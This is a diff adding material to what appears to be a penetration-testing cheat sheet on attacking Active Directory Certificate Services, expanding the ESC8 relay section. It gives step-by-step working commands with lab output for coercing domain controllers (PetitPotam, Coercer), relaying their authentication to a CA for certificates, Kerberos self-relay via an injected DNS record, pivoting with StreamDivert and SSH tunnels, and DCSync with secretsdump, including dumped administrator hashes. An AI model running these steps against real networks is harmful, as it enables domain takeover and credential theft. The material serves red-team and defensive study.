@@ -921,12 +921,158 @@ Certipy v4.3.0 - by Oliver Lyak (ly4k)
 
 ### ESC8
 
-Web enrollment is enabled over HTTP without EPA. Relay the NTLM authentication of a DC to it and get a certificate as the DC machine account, then DCSync. `find` shows it as `Web Enrollment HTTP Enabled : True`.
+Web enrollment is enabled over HTTP, or over HTTPS without EPA, and `Request Disposition` is `Issue`. Coerce a machine to authenticate to you, relay its NTLM authentication to `/certsrv/certfnsh.asp` and get a certificate as that machine account, then DCSync. `find` shows it as `Web Enrollment HTTP Enabled : True`. A machine cannot be relayed back to itself, so relay a DC to a CA on another server, or use the Kerberos relay below when the CA runs on the only DC.
 
 ```
 $ certipy relay -target http://$ca_host/certsrv/certfnsh.asp -template DomainController
 $ coercer coerce -u $username -p $password -d $domain -l $listener -t $dc_ip --always-continue
 $ certipy auth -pfx $dc_name.pfx -dc-ip $dc_ip
+$ secretsdump.py $domain/'$dc_name$'@$dc_host -hashes :$hash -just-dc-user administrator
+```
+
+Use `-template DomainController` for a DC and `-template Machine` for any other computer.
+
+#### Relay a DC to a CA on another server
+
+Here the CA runs on DC2, so DC1 is coerced and relayed to it. Find the CA first with the NetExec module.
+
+```
+$ netexec ldap dc2 -u mike.silver -p P@ssw0rd -M certipy-find
+LDAP        10.0.17.65      389    DC2              [*] Windows Server 2022 Build 20348 (name:DC2) (domain:dismay.hsm) (signing:None) (channel binding:Never)
+LDAP        10.0.17.65      389    DC2              [+] dismay.hsm\mike.silver:P@ssw0rd
+CERTIPY-... 10.0.17.65      389    DC2              Certificate Authorities
+CERTIPY-... 10.0.17.65      389    DC2                0
+CERTIPY-... 10.0.17.65      389    DC2                  CA Name                             : dismay-DC2-CA
+CERTIPY-... 10.0.17.65      389    DC2                  DNS Name                            : DC2.dismay.hsm
+CERTIPY-... 10.0.17.65      389    DC2                  Certificate Subject                 : CN=dismay-DC2-CA, DC=dismay, DC=hsm
+CERTIPY-... 10.0.17.65      389    DC2                  Web Enrollment
+CERTIPY-... 10.0.17.65      389    DC2                    HTTP
+CERTIPY-... 10.0.17.65      389    DC2                      Enabled                         : True
+CERTIPY-... 10.0.17.65      389    DC2                    HTTPS
+CERTIPY-... 10.0.17.65      389    DC2                      Enabled                         : False
+CERTIPY-... 10.0.17.65      389    DC2                  User Specified SAN                  : Disabled
+CERTIPY-... 10.0.17.65      389    DC2                  Request Disposition                 : Issue
+CERTIPY-... 10.0.17.65      389    DC2                  Enforce Encryption for Requests     : Enabled
+CERTIPY-... 10.0.17.65      389    DC2                  [!] Vulnerabilities
+CERTIPY-... 10.0.17.65      389    DC2                    ESC8                              : Web Enrollment is enabled over HTTP.
+CERTIPY-... 10.0.17.65      389    DC2              Certificate Templates                   : [!] Could not find any certificate templates
+```
+
+Start the relay, coerce DC1 to the listener, then the certificate comes in.
+
+```
+$ coercer coerce -u mike.silver -p 'P@ssw0rd' -d dismay.hsm -l 10.200.106.17 -t 10.0.22.224 --always-continue
+[info] Starting coerce mode
+[info] Scanning target 10.0.22.224
+[*] DCERPC portmapper discovered ports: 49664,49665,49666,49667,49668,55396,49670,55370,55376,55411,55382
+[+] DCERPC port '55370' is accessible!
+   [+] Successful bind to interface (12345678-1234-ABCD-EF00-0123456789AB, 1.0)!
+      [!] (NO_AUTH_RECEIVED) MS-RPRN──>RpcRemoteFindFirstPrinterChangeNotification(pszLocalMachine='\\10.200.106.17\x00')
+[+] SMB named pipe '\PIPE\lsarpc' is accessible!
+   [+] Successful bind to interface (c681d488-d850-11d0-8c52-00c04fd90f7e, 1.0)!
+      [+] (ERROR_BAD_NETPATH) MS-EFSR──>EfsRpcAddUsersToFile(FileName='\\10.200.106.17\VFSBMgjd\file.txt\x00')
+```
+
+```
+$ certipy relay -target 'http://10.0.17.65/certsrv/certfnsh.asp' -template DomainController
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Targeting http://10.0.17.65/certsrv/certfnsh.asp (ESC8)
+[*] Listening on 0.0.0.0:445
+[*] Setting up SMB Server on port 445
+[*] (SMB): Received connection from 10.0.22.224, attacking target http://10.0.17.65
+[*] (SMB): Authenticating connection from DISMAY/DC1$@10.0.22.224 against http://10.0.17.65 SUCCEED [1]
+[*] Requesting certificate for 'DISMAY\\DC1$' based on the template 'DomainController'
+[*] Certificate issued with request ID 13
+[*] Retrieving certificate for request ID: 13
+[*] Got certificate with DNS Host Name 'DC1.dismay.hsm'
+[*] Certificate object SID is 'S-1-5-21-1359501962-4064634841-3558559731-1000'
+[*] Saving certificate and private key to 'dc1.pfx'
+[*] Wrote certificate and private key to 'dc1.pfx'
+[*] Exiting...
+```
+
+```
+$ certipy auth -pfx dc1.pfx -dc-ip 10.0.17.65
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Certificate identities:
+[*]     SAN DNS Host Name: 'DC1.dismay.hsm'
+[*]     Security Extension SID: 'S-1-5-21-1359501962-4064634841-3558559731-1000'
+[*] Using principal: 'dc1$@dismay.hsm'
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saving credential cache to 'dc1.ccache'
+[*] Wrote credential cache to 'dc1.ccache'
+[*] Trying to retrieve NT hash for 'dc1$'
+[*] Got hash for 'dc1$@dismay.hsm': aad3b435b51404eeaad3b435b51404ee:ab4d448454e761b2f7bc35039f8fa5fe
+```
+
+With the DC machine account, DCSync the domain.
+
+```
+$ secretsdump.py dismay.hsm/'dc1$'@dc1.dismay.hsm -hashes :ab4d448454e761b2f7bc35039f8fa5fe -just-dc-user administrator
+Impacket v0.14.0.dev0+20261104.142624.0b3ef2b9 - Copyright Fortra, LLC and its affiliated companies
+
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:b20bd68c786d847c122ed2b1e8ab60b0:::
+[*] Kerberos keys grabbed
+Administrator:aes256-cts-hmac-sha1-96:1967ef2ca07699ad25d1cd876037987e0e5afafd1d382d94d619ea42701007e4
+[*] Cleaning up...
+```
+
+#### Relay any computer with the Machine template
+
+When the CA is on a separate server, relay a normal machine account and get a certificate with `-template Machine`. Here NetExec `coerce_plus` triggers the coercion.
+
+```
+$ netexec smb file01.corp.local -u j.smith -p 'P@ssw0rd' -M coerce_plus -o LISTENER=10.8.1.9
+SMB         172.16.11.50    445    FILE01           [*] Windows 10 / Server 2019 Build 17763 x64 (name:FILE01) (domain:corp.local) (signing:False) (SMBv1:False)
+SMB         172.16.11.50    445    FILE01           [+] corp.local\j.smith:P@ssw0rd
+COERCE_PLUS 172.16.11.50    445    FILE01           VULNERABLE, PetitPotam
+COERCE_PLUS 172.16.11.50    445    FILE01           Exploit Success, lsarpc\EfsRpcAddUsersToFile
+```
+
+```
+$ certipy relay -target http://172.16.11.101/certsrv/certfnsh.asp -template Machine
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Targeting http://172.16.11.101/certsrv/certfnsh.asp (ESC8)
+[*] Listening on 0.0.0.0:445
+[*] Requesting certificate for 'CORP\\FILE01$' based on the template 'Machine'
+[*] Got certificate with DNS Host Name 'file01.corp.local'
+[*] Certificate object SID is 'S-1-5-21-102928273-333185529-3642627421-1106'
+[*] Saved certificate and private key to 'file01.pfx'
+[*] Exiting...
+```
+
+```
+$ certipy auth -pfx file01.pfx -dc-ip 172.16.11.101
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Using principal: file01$@corp.local
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Got hash for 'file01$@corp.local': aad3b435b51404eeaad3b435b51404ee:969985faf57994d266a0fc5bb48ab1e8
+```
+
+That machine account can then be used for RBCD or further relaying against the DC.
+
+#### CA on the only DC: Kerberos relay
+
+When the CA runs on the only DC, there is no second server to relay NTLM to. Add a DNS record that points the DC's own name back to you with an empty `CREDENTIAL_TARGET_INFORMATION` structure, coerce the DC over Kerberos, and relay it to itself.
+
+```
+$ bloodyAD -u Rosie.Powell -p Cicada123 -d cicada.vl -k --host DC-JPQ225.cicada.vl add dnsRecord DC-JPQ2251UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAYBAAAA 10.8.0.210
+[+] DC-JPQ2251UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAYBAAAA has been successfully added
+```
+
+```
+$ netexec smb DC-JPQ225.cicada.vl -u Rosie.Powell -p Cicada123 -k -M coerce_plus -o LISTENER=DC-JPQ2251UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAYBAAAA METHOD=PetitPotam
+SMB         DC-JPQ225.cicada.vl 445    DC-JPQ225        [+] cicada.vl\Rosie.Powell:Cicada123
+COERCE_PLUS DC-JPQ225.cicada.vl 445    DC-JPQ225        VULNERABLE, PetitPotam
+COERCE_PLUS DC-JPQ225.cicada.vl 445    DC-JPQ225        Exploit Success, lsarpc\EfsRpcAddUsersToFile
 ```
 
 ```
@@ -968,6 +1114,35 @@ Certipy v5.0.3 - by Oliver Lyak (ly4k)
 [*] Trying to retrieve NT hash for 'dc-jpq225$'
 [*] Got hash for 'dc-jpq225$@cicada.vl': aad3b435b51404eeaad3b435b51404ee:a65952c664e9cf5de60195626edbeee3
 ```
+
+#### Relay from inside the network with a port divert
+
+When you only have a shell on a pivot host and cannot reach the DC's RPC from your box, forward the coerced SMB back through that host. The DC refuses to connect to its own port 445, so run [StreamDivert](https://github.com/jellever/StreamDivert) on the pivot to redirect inbound 445 to a local port you tunnel over SSH, then relay with `ntlmrelayx`.
+
+```
+PS C:\temp> type config.txt
+tcp < 445 0.0.0.0 -> 127.0.0.1 4445
+PS C:\temp> .\StreamDivert.exe .\config.txt -f -v
+[*] Parsing config file...
+[*] Parsed 1 inbound and 0 outbound relay entries.
+[*] Starting packet diverters...
+[*] InboundTCPDivertProxy(445:?) Start
+```
+
+Tunnel the diverted port back to your relay, then run `ntlmrelayx` against the CA.
+
+```
+$ ssh -R 4445:127.0.0.1:445 Administrator@BERSRV200
+$ ntlmrelayx.py -t http://BERSRV105.kaiju.vl/certsrv/certfnsh.asp -smb2support --adcs --template 'DomainController' --no-http-server
+[*] Running in relay mode to single host
+[*] Servers started, waiting for connections
+[*] Authenticating against http://BERSRV105.kaiju.vl as KAIJU/BERSRV100$ SUCCEED
+[*] GOT CERTIFICATE! ID 3
+[*] Base64 certificate of user BERSRV100$:
+MIISvQIBAzCCEncGCSqGSIb3DQEHAaCCEmgEghJk...
+```
+
+Save the base64 blob as a `.pfx` and authenticate with `certipy auth` as above.
 
 ### ESC9
 
@@ -1516,6 +1691,8 @@ Certipy v5.0.2 - by Oliver Lyak (ly4k)
 ### Strong Certificate Mapping
 
 Since February 2025, domain controllers move to Full Enforcement mode when the `StrongCertificateBindingEnforcement` registry key is not set (KB5014754). They refuse certificates that are not strongly mapped, so a certificate without the SID of the account fails with `Object SID mismatch`. Add `-sid` with the SID of the user you impersonate, and check the `Certificate object SID` line in the `req` output.
+
+`-sid` only helps when the CA itself knows the SID extension. If the CA was never patched for KB5014754 (older than May 2022), it drops the SID even when you supply it, so the certificate still has no SID and `auth` fails on a patched DC. [Certipy issue #208](https://github.com/ly4k/Certipy/issues/208) covers this: against an unpatched CA, fall back to ESC15 or ESC9/ESC10 instead of relying on the SID extension.
 
 ### Key Size
 
